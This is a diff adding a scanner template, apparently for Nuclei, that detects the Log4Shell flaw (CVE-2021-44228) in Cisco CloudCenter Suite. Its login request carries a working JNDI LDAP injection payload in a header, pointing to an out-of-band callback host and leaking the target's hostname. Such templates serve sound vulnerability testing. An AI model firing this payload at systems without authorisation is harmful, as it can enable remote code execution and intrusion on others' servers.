@@ -1,0 +1,52 @@
+id: cisco-cloudcenter-suite-log4j-rce
+info:
+  name: Cisco CloudCenter Suite (Log4j) - Remote Code Execution
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - jndi
+  - log4j
+  - rce
+  - oast
+  - cloudcenter
+  - cisco
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - '@timeout: 10s
+
+    POST /suite-auth/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: application/json, text/plain, */${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.accept.{{interactsh-url}}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{randstr}}@{{randstr}}.com","password":"{{randstr}}","tenantName":"{{randstr}}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - X-RateLimit-Limit-suite-gateway_suite-auth
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - cisco
